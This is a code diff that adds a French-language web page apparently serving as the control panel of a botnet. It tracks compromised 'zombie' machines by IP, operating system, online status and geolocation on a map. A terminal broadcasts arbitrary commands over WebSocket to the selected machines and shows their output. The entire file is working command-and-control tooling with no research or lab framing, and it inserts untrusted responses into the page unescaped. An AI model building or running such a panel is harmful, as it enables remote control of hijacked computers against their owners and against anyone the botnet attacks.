@@ -1,0 +1,142 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Tableau de bord des zombies</title>
+    <link rel="stylesheet" href="https://unpkg.com/leaflet/dist/leaflet.css" />
+    <script src="https://unpkg.com/leaflet/dist/leaflet.js"></script>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/socket.io/4.0.1/socket.io.js"></script>
+    <style>
+        body { font-family: Arial, sans-serif; background-color: #1e272e; color: #d2dae2; margin: 0; padding: 0; }
+        h1, h2 { text-align: center; color: #ffa801; }
+        #map { height: 500px; width: 95%; margin: 20px auto; border-radius: 10px; box-shadow: 0 0 20px rgba(0, 0, 0, 0.3); }
+        table { width: 95%; margin: 20px auto; border-collapse: collapse; border-radius: 10px; overflow: hidden; box-shadow: 0 0 20px rgba(0, 0, 0, 0.3); background-color: #34495e; }
+        table, th, td { border: 1px solid #34495e; padding: 15px; text-align: center; }
+        th { background-color: #ffa801; color: #fff; }
+        .status-online { color: #4cd137; font-weight: bold; }
+        .status-offline { color: #e84118; font-weight: bold; }
+        #command-output { background: #2c3e50; color: #ecf0f1; padding: 15px; margin-top: 20px; height: 200px; overflow-y: scroll; box-shadow: 0 0 20px rgba(0, 0, 0, 0.3); border-radius: 10px; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>Tableau de bord des zombies</h1>
+        <h2>Zombies connectés</h2>
+        <table>
+            <thead>
+                <tr>
+                    <th>Sélectionner</th>
+                    <th>Status</th>
+                    <th>ID</th>
+                    <th>IP Address</th>
+                    <th>OS</th>
+                </tr>
+            </thead>
+            <tbody id="zombie-table-body"></tbody>
+        </table>
+
+        <h2>Carte des zombies</h2>
+        <div id="map"></div>
+
+        <h2>Terminal</h2>
+        <div id="command-output">
+            <h3>Terminal</h3>
+            <div id="output"></div>
+            <input id="terminal-input" type="text" placeholder="Entrez votre commande ici..." 
+                   style="width: 100%; background: #34495e; color: #ecf0f1; border: none; padding: 10px; margin-top: 5px; box-shadow: 0 0 10px rgba(0, 0, 0, 0.3);">
+        </div>
+    </div>
+
+    <script>
+        const terminalInput = document.getElementById('terminal-input');
+        const outputDiv = document.getElementById('output');
+        const tbody = document.getElementById('zombie-table-body');
+        const map = L.map('map').setView([0, 0], 2); // Carte centrée sur le monde
+
+        L.tileLayer('https://{s}.tile.openstreetmap.org/{z}/{x}/{y}.png', {
+            attribution: '&copy; <a href="https://www.openstreetmap.org/copyright">OpenStreetMap</a> contributors'
+        }).addTo(map);
+
+        // Connexion au serveur WebSocket
+        const socket = io.connect('http://' + document.domain + ':' + location.port);
+
+        // Fonction pour mettre à jour les zombies
+        function refreshZombies() {
+            fetch('/zombies')
+                .then(response => response.json())
+                .then(data => {
+                    tbody.innerHTML = ''; // Effacer les anciennes données
+                    map.eachLayer(layer => {
+                        if (layer instanceof L.Marker) map.removeLayer(layer);
+                    });
+
+                    if (data.message) {
+                        tbody.innerHTML = `<tr><td colspan="5">${data.message}</td></tr>`;
+                        return;
+                    }
+
+                    Object.entries(data).forEach(([zombieId, zombieInfo]) => {
+                        const isOnline = (Date.now() / 1000) - zombieInfo.last_seen < 60;
+                        tbody.innerHTML += `
+                            <tr>
+                                <td><input type="checkbox" class="zombie-checkbox" value="${zombieId}"></td>
+                                <td class="${isOnline ? 'status-online' : 'status-offline'}">
+                                    ${isOnline ? 'En ligne 🎃' : 'Hors ligne 🥶'}
+                                </td>
+                                <td>${zombieId}</td>
+                                <td>${zombieInfo.ip || 'N/A'}</td>
+                                <td>${zombieInfo.os || 'N/A'}</td>
+                            </tr>`;
+
+                        // Ajout des marqueurs sur la carte
+                        if (zombieInfo.geolocation && zombieInfo.geolocation.latitude && zombieInfo.geolocation.longitude) {
+                            const marker = L.marker([zombieInfo.geolocation.latitude, zombieInfo.geolocation.longitude]).addTo(map);
+                            marker.bindPopup(`
+                                <strong>ID:</strong> ${zombieId}<br>
+                                <strong>IP:</strong> ${zombieInfo.ip}<br>
+                                <strong>OS:</strong> ${zombieInfo.os}<br>
+                                <strong>Localisation:</strong> ${zombieInfo.geolocation.city}, ${zombieInfo.geolocation.country}
+                            `);
+                        }
+                    });
+                })
+                .catch(err => console.error("Erreur lors du rafraîchissement des zombies :", err));
+        }
+
+        // Rafraîchir les zombies toutes les 10 secondes
+        setInterval(refreshZombies, 10000);
+        refreshZombies(); // Premier rafraîchissement
+
+        // Capture des commandes
+        terminalInput.addEventListener('keypress', function (e) {
+            if (e.key === 'Enter') {
+                const command = terminalInput.value.trim();
+                if (!command) return;
+
+                const selectedZombies = Array.from(document.querySelectorAll('.zombie-checkbox:checked'))
+                    .map(checkbox => checkbox.value);
+
+                if (selectedZombies.length === 0) {
+                    outputDiv.innerHTML += `<p style="color: red;">Aucun zombie sélectionné !</p>`;
+                    return;
+                }
+
+                outputDiv.innerHTML += `<p><strong>Commande :</strong> ${command}</p>`;
+                terminalInput.value = '';
+
+                // Envoyer la commande via WebSocket
+                socket.emit('send_command', { zombie_ids: selectedZombies, command });
+            }
+        });
+
+        // Réception des réponses des zombies
+        socket.on('command_response', function (data) {
+            Object.entries(data).forEach(([zombieId, response]) => {
+                outputDiv.innerHTML += `<p><strong>${zombieId} :</strong> ${response}</p>`;
+            });
+            outputDiv.scrollTop = outputDiv.scrollHeight; // Scroll automatique
+        });
+    </script>
+</body>
+</html>
